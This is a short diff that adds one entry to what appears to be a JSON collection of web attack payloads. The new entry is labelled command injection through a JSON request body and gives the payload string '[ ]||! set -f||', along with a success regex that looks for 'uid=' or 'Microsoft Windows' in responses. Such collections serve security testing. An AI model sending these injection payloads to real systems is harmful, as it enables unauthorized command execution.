@@ -295,5 +295,16 @@
       "expected_status_code": 200,
       "success_regex": "uid=|gid=|Microsoft Windows|Volume Serial"
     }
+  },
+  {
+    "payload_id": "OWP-474941",
+    "vulnerability_category": "Injection (Command Injection)",
+    "target_technology": "Generic",
+    "injection_point": "body_json",
+    "payload_string": "[ ]||! set -f||",
+    "validation": {
+      "expected_status_code": 200,
+      "success_regex": "uid=|gid=|Microsoft Windows|Volume Serial"
+    }
   }
 ]
